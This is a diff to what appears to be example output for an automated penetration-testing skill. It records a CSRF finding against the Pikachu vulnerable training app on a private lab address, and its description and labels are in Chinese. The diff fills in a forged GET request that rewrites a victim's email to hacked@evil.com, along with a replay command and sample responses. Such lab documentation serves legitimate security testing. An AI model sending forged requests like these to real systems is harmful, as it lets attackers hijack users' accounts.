@@ -203,12 +203,12 @@ python {SKILL_ROOT}/scripts/http_test.py --url "<URL>" --method <METHOD> \
       "severity": "medium",
       "confidence": "confirmed",
       "authenticated": true,
-      "target_url": "http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=<PHONE-REDACTED>&email=<EMAIL-REDACTED>&add=hacked&submit=submit",
+      "target_url": "http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=13800000000&email=hacked@evil.com&add=hacked&submit=submit",
       "description": "用户资料修改接口使用GET请求且无CSRF Token防护，攻击者构造恶意链接诱导用户点击即可修改其邮箱、密码等敏感信息。",
       "http_test_commands": [
         {
           "label": "回放 CSRF 恶意修改请求",
-          "command": "python \"d:/vibe_pentest/scripts/http_test.py\" --url \"http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=<PHONE-REDACTED>&email=<EMAIL-REDACTED>&add=hacked&submit=submit\" --method GET --show-command --show-summary --include-headers",
+          "command": "python \"d:/vibe_pentest/scripts/http_test.py\" --url \"http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=13800000000&email=hacked@evil.com&add=hacked&submit=submit\" --method GET --show-command --show-summary --include-headers",
           "expected_evidence": "响应体显示资料已修改成功。"
         }
       ],
@@ -225,7 +225,7 @@ python {SKILL_ROOT}/scripts/http_test.py --url "<URL>" --method <METHOD> \
           "response": {
             "status_code": 200,
             "headers": {"Content-Type": "text/html"},
-            "body": "个人资料页面 - 邮箱: <EMAIL-REDACTED>"
+            "body": "个人资料页面 - 邮箱: pikachu@pikachu.com"
           }
         },
         {
@@ -233,7 +233,7 @@ python {SKILL_ROOT}/scripts/http_test.py --url "<URL>" --method <METHOD> \
           "label": "CSRF恶意修改邮箱",
           "request": {
             "method": "GET",
-            "url": "http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=<PHONE-REDACTED>&email=<EMAIL-REDACTED>&add=hacked&submit=submit",
+            "url": "http://192.168.1.133:8000/vul/csrf/csrfget/csrf_get_edit.php?sex=1&phonenum=13800000000&email=hacked@evil.com&add=hacked&submit=submit",
             "headers": {},
             "body": null
           },
